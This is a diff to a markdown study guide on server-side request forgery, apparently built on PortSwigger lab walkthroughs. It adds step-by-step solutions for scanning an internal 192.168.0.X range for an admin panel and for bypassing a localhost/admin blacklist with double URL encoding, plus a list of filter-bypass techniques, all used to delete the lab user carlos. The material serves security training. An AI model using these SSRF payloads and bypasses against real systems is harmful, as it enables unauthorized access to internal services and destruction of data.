@@ -126,14 +126,14 @@ Purpose: This application's stock check feature is vulnerable to SSRF. To solve 
 </details>
 
 <details>
-<summary>3. Server Side Request Forgery - SSRF. What is it? How does it work? by z3nsh3ll</summary>
+<summary>2. Server Side Request Forgery - SSRF. What is it? How does it work? by z3nsh3ll</summary>
 
 Video: https://www.youtube.com/watch?v=4oXH8qRqDPQ
 Purpose: What is it? How does it work? We'll demonstrate a basic SSRF attack against the local server. In other words, we'll manipulate the server into attacking itself.  
 </details>
 
 <details>
-<summary>4. Basic SSRF against the local server — Michael Sommer</summary>
+<summary>3. Basic SSRF against the local server — Michael Sommer</summary>
 
 Platform: YouTube
 Video: https://www.youtube.com/watch?v=yblAc0upHC4
@@ -159,15 +159,167 @@ stockApi=http://192.168.0.68/admin
 
 ##### Lab: Basic SSRF against another back-end system
 
+This lab has a stock check feature which fetches data from an internal system.
 
+<details>
+<summary>Lab details, screenshots & walkthrough 0.2</summary>
+
+To solve the lab, use the stock check functionality to scan the internal `192.168.0.X` range for admin interface on port `8080`, then use it to delete the use `carlos`.
+
+**Screenshots:**
+
+![Product page - Check stock](images/lab-0.2-basic-ssrf-against-another-back-end-system/01-product-check-stock.png)
+
+![Intercepted stock request](images/lab-0.2-basic-ssrf-against-another-back-end-system/02-intercept-post-product-stock.png)
+
+![Original stock API request](images/lab-0.2-basic-ssrf-against-another-back-end-system/03-repeater-original-request-200.png)
+
+![Localhost test](images/lab-0.2-basic-ssrf-against-another-back-end-system/04-localhost-test-500.png)
+
+![192.168.0.1 admin test](images/lab-0.2-basic-ssrf-against-another-back-end-system/05-test-192-168-0-1-admin-400.png)
+
+![Intruder scan setup](images/lab-0.2-basic-ssrf-against-another-back-end-system/06-intruder-scan-192-168-0-x-8080.png)
+
+![Intruder result - payload 48 admin panel](images/lab-0.2-basic-ssrf-against-another-back-end-system/07-intruder-result-payload-48-admin-panel.png)
+
+![Show response in browser](images/lab-0.2-basic-ssrf-against-another-back-end-system/08-burp-show-response-in-browser.png)
+
+![Delete request in browser history](images/lab-0.2-basic-ssrf-against-another-back-end-system/09-browser-delete-request-line.png)
+
+![SSRF deletion request](images/lab-0.2-basic-ssrf-against-another-back-end-system/10-ssrf-delete-carlos-302.png)
+
+![Lab solved](images/lab-0.2-basic-ssrf-against-another-back-end-system/11-lab-solved.png)
+
+##### Tutorial
+
+1. Open a product page and click **Check stock**.
+2. Intercept `POST /product/stock` in Burp Suite and locate the `stockApi` parameter (original value points to `http://192.168.0.1:8080/product/stock/check?productId=1&storeId=1`).
+3. Test `stockApi=http://127.0.0.1` → `500` "Could not connect to external stock check service" (no admin interface on localhost).
+4. Test `stockApi=http://192.168.0.1:8080/admin` → `400` "Missing parameter".
+5. Send the request to Burp Intruder and scan the internal range: Sniper attack, Numbers payload in the last octet of `stockApi=http://192.168.0.X:8080/admin`.
+6. Payload `48` returns `200` with the admin panel — the admin interface is at `http://192.168.0.48:8080/admin`.
+7. Find the deletion endpoint for `carlos`: `/admin/delete?username=carlos`.
+8. Set `stockApi=http://192.168.0.48:8080/admin/delete?username=carlos` and send the request → `302` redirect back to `/admin`.
+9. Verify the lab banner: "Congratulations, you solved the lab!"
+
+##### Reference
+
+<details>
+<summary>4. SSRF - Lab #2 Basic SSRF against another back-end system — Rana Khalil </summary>
+
+Video: https://www.youtube.com/watch?v=t4Hrq7TCTPU
+Purpose: This application's stock check feature is vulnerable to SSRF. To solve the lab, we use the stock check functionality to scan the internal 192.168.0.X range for an admin interface on port 8080, then use it to delete the user carlos.
+
+</details>
+
+<details>
+<summary>5. How To Search For SSRF! By Intigriti</summary>
+
+Video: https://www.youtube.com/watch?v=Ku6CK3Aes8Y
+Purpose: Learn how to find server-side request forgery (SSRF) vulnerabilities. We are going to have a look at what to look out for in HTTP requests. After that, we demonstrate one possible attack scenario (including Burp Suite Intruder) that you can use in your daily arsenal!  
+</details>
+
+<details>
+<summary>6. Basic SSRF against another back end system (Video solution) — Michael Sommer</summary>
+
+Platform: YouTube
+Video: https://www.youtube.com/watch?v=Y26I3blLTdk
+Purpose: This video shows the lab solution of "Basic SSRF against another back end system" from Web Security Academy (Portswigger)
+
+</details>
+
+</details>
 
 ## Circumventing common SSRF defenses
 
+It is common to see applications containing SSRF behaviour together with defenses aimed at preventing malicious exploitation. Often, these defenses can be circumvented.
+
 ### SSRF with blacklist-based input filters
+
+Some applications block containing hostsnames like `127.0.0.1` and `localhost`, or sensitive URLs like `/admin`. In this situation, you can often circumvent the filter using the following techniques:
+
+- Use an alternative IP representation of `127.0.0.1`, such as `2130706433`, `017700000001`, `127.1`
+- Register your own domain name that resolves to `127.0.0.1`. You can use `spoofed.burpcollaborator.net` for this purpose.
+- Obfuscate blocked strings using URL encoding or case variation.
+- Provide a URL that you control, which redirect to the target URL. Try using different redirect codes, as well as different protocols for the target URL. For example, switching from an `http:` to `https:` URL during the redirect has been shown to bypass some anti-SSRF filters.
 
 ##### Lab: SSRF with blacklist-based input filter
 
+This lab has a stock check feature which fetches data from an internal system.
+
+<details>
+<summary>Lab details, screenshots & walkthrough 0.3</summary>
+
+To solve the lab, change the stock URL to access the admin interface at `http://localhost/admin` and delete the user `carlos`.
+
+The developer has deployed two weak anti-SSRF defenses that you will need to bypass.
+
+**Screenshots:**
+
+![Product page - Check stock](images/lab-0.3-ssrf-with-blacklist-based-input-filter/01-product-check-stock.png)
+
+![Intercepted stock request](images/lab-0.3-ssrf-with-blacklist-based-input-filter/02-intercept-post-product-stock.png)
+
+![Original stock API request](images/lab-0.3-ssrf-with-blacklist-based-input-filter/03-repeater-original-request-200.png)
+
+![Localhost blocked](images/lab-0.3-ssrf-with-blacklist-based-input-filter/04-localhost-blocked-400.png)
+
+![Double-encode k - localhost root](images/lab-0.3-ssrf-with-blacklist-based-input-filter/05-double-encode-k-localhost-root.png)
+
+![Double-encode h - admin still blocked](images/lab-0.3-ssrf-with-blacklist-based-input-filter/06-double-encode-h-admin-blocked-400.png)
+
+![Double-encode localhost and admin - admin panel](images/lab-0.3-ssrf-with-blacklist-based-input-filter/07-double-encode-localhost-admin-panel.png)
+
+![Show response in browser](images/lab-0.3-ssrf-with-blacklist-based-input-filter/08-burp-show-response-in-browser.png)
+
+![Admin access restriction](images/lab-0.3-ssrf-with-blacklist-based-input-filter/09-direct-admin-restriction.png)
+
+![SSRF deletion request](images/lab-0.3-ssrf-with-blacklist-based-input-filter/10-ssrf-delete-carlos-302.png)
+
+![Lab solved](images/lab-0.3-ssrf-with-blacklist-based-input-filter/11-lab-solved.png)
+
+##### Tutorials
+
+1. Open a product page and click **Check stock**.
+2. Intercept `POST /product/stock` in Burp Suite and locate the `stockApi` parameter (original value points to `http://stock.weliketoshop.net:8080/product/stock/check?productId=1&storeId=1`).
+3. Test `stockApi=http://localhost/` → `400` "External stock check blocked for security reasons" (blacklist defense is active).
+4. Bypass the `localhost` string with double URL encoding, e.g. `http://Local%256B0st/` (`%256B` → `%6B` → `k`) — homepage is fetched.
+5. Test `http://local%25680st/admin/` (`%2568` → `%68` → `h`) → still `400` blocked.
+6. Double-encode the `a` in `admin` too: `http://Local%25680st/%2561dmin/` (`%2561` → `%61` → `a`) → admin panel returned.
+7. Find the deletion endpoint for `carlos` and apply the same encoding: `stockApi=http://Local%25680st/%2561dmin/delete?username=carlos` → `302` redirect back to `/admin`.
+8. Verify the lab banner: "Congratulations, you solved the lab!"
+
+##### Reference
+
+<details>
+<summary>7. SSRF - Lab #3 Basic SSRF with blacklist-based input filter — Rana Khalil </summary>
+
+Video: https://www.youtube.com/watch?v=vO0EqpX6PCQ
+Purpose: This application's stock check feature is vulnerable to SSRF. The developer has deployed two weak anti-SSRF defenses that will need to be bypassed. To solve the lab, we bypass the defenses and change the stock check URL to access the admin interface at http://localhost/admin and delete the user carlos.
+
+</details>
+
+<details>
+<summary>8. How to Circumvent SSRF Protection! By Intigriti</summary>
+
+Video: https://www.youtube.com/watch?v=YGyEH3qDtWg
+Purpose:  Learn how to find server-side request forgery (SSRF) vulnerabilities. We are going to have a look at what to look out for in HTTP requests. After that, we demonstrate how we can circumvent an existing SSRF protection in place by the application.
+</details>
+
+<details>
+<summary>9. Basic SSRF with blacklist based input filter (Video solution) — Michael Sommer</summary>
+
+Platform: YouTube
+Video: https://www.youtube.com/watch?v=y_lq8mfUwcs
+Purpose: This video shows the lab solution of "SSRF with blacklist based input filter" from Web Security Academy (Portswigger)
+
+</details>
+
+</details>
+
 ### SSRF with whitelist-based input filters
+
+
 
 ### Bypassing SSRF filters via open redirection
 
